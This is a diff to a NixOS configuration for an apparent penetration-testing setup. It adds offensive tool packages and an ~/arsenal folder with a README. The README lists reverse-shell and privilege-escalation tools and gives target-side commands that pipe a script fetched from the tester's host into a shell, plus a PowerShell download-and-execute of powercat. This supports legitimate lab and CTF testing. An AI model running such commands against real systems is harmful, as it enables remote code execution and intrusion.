@@ -13,6 +13,12 @@
 let
   pick = set: name: lib.optional (builtins.hasAttr name set) (builtins.getAttr name set);
 
+  # Primary user's account, for the ~/arsenal rules below (never hardcode the
+  # home path; derive it from the account NixOS created).
+  user = config.bootxnix.user;
+  home = config.users.users.${user}.home;
+  group = config.users.users.${user}.group;
+
   # penelope: nixpkgs if present, else the pinned flake input built by hand.
   # It is one stdlib-only Python file, so no dependency closure is needed.
   penelopePkg =
@@ -70,7 +76,7 @@ in
     ]
     # AD / Windows / lateral movement
     ++ builtins.concatLists [
-      (pick pkgs "impacket")
+      (pick pkgs.python3Packages "impacket")   # top-level pkgs.impacket doesn't exist; scripts live here (impacket-smbserver, -secretsdump, ...)
       (pick pkgs "sshpass")
       (pick pkgs "freerdp")
       (pick pkgs "wireguard-tools")
@@ -144,6 +150,7 @@ in
       (pick pkgs "wireshark")
       (pick pkgs "bettercap")
       (pick pkgs "dsniff")
+      (pick pkgs "kcat")            # Kafka producer/consumer client (formerly kafkacat; binary is `kcat`)
     ]
     # Payloads / Wordlists
     ++ builtins.concatLists [
@@ -163,6 +170,29 @@ in
   # Layout inside is the collection's own: rockyou.txt, nmap.lst, seclists/.
   environment.etc = lib.optionalAttrs (pkgs ? wordlists) {
     "bootxnix/wordlists".source = "${pkgs.wordlists}/share/wordlists";
+  } // {
+    # Reminder seeded into ~/arsenal/README (tmpfiles C, below) so the workflow
+    # is discoverable from the file tree, not from memorised shell functions.
+    "arsenal/README".text = ''
+      ~/arsenal - upload-to-target payloads for the box you are on.
+
+        shells/   reverse-shell scripts  (powercat, ConPtyShell)
+        enum/     privesc enum           (pspy64/32, linpeas, LinEnum, lse, winPEAS)
+
+      Empty until you fetch. Populate / refresh (pulls from the internet):
+
+        arsenal
+
+      Serve to a target over the VPN tunnel:
+
+        cd ~/arsenal/enum && serve 80
+        # target (linux):   curl http://<your-tun0-ip>/linpeas.sh | sh
+        #        (windows):  IEX(IWR -UseBasicParsing http://<ip>/powercat.ps1); powercat ...
+        #                    then upload pspy64 / winPEASx64.exe and run on the box
+
+      These live in your home, not the Nix store: `arsenal` re-fetches current
+      versions on demand, and anything you drop in these dirs by hand stays.
+    '';
   };
 
   environment.sessionVariables =
@@ -173,6 +203,13 @@ in
   # was sitting at ~/wordlists is replaced - it is a link, not a place to put
   # your own lists. Keep those elsewhere and reach them by their own path.
   systemd.tmpfiles.rules = lib.optionals (pkgs ? wordlists) [
-    "L+ ${config.users.users.${config.bootxnix.user}.home}/wordlists - - - - /etc/bootxnix/wordlists"
+    "L+ ${home}/wordlists - - - - /etc/bootxnix/wordlists"
+  ] ++ [
+    # ~/arsenal is visible at login even when empty; the `arsenal` helper fills
+    # shells/ and enum/. C seeds the README once and never clobbers your edits.
+    "d ${home}/arsenal 0755 ${user} ${group} -"
+    "d ${home}/arsenal/shells 0755 ${user} ${group} -"
+    "d ${home}/arsenal/enum 0755 ${user} ${group} -"
+    "C ${home}/arsenal/README 0644 ${user} ${group} - /etc/arsenal/README"
   ];
 }
